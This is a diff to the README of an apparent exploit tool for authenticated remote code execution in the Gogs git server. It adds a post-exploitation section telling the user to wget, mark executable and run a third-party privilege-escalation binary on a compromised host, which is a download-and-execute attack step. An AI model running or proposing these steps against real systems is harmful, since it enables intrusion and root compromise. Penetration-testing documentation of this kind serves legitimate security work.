@@ -96,6 +96,23 @@ python3 gogs.py 10.0.0.1:3000 --cookie "i_like_gogs=abc123..." --cmd "id"
 | `--ssl` | Use HTTPS |
 | `--preflight-only` | Only run pre-flight checks |
 
+## Post-Exploitation
+
+Once you have a shell on the target, the Gogs process typically runs as a
+low-privileged user (e.g. `git` in Docker). To attempt privilege escalation
+to root, download and run the [lpe-toolkit](https://github.com/portbuster1337/lpe-toolkit)
+binary from the project's releases page:
+
+```bash
+# From your shell session:
+wget https://github.com/portbuster1337/lpe-toolkit/releases/latest/download/lpe-toolkit-linux-amd64
+chmod +x lpe-toolkit-linux-amd64
+./lpe-toolkit-linux-amd64
+```
+
+The toolkit enumerates kernel exploits, misconfigurations, and other common
+escalation vectors.
+
 ## References
 
 - **Rapid7 blog post** — [Authenticated RCE via Argument Injection in Gogs
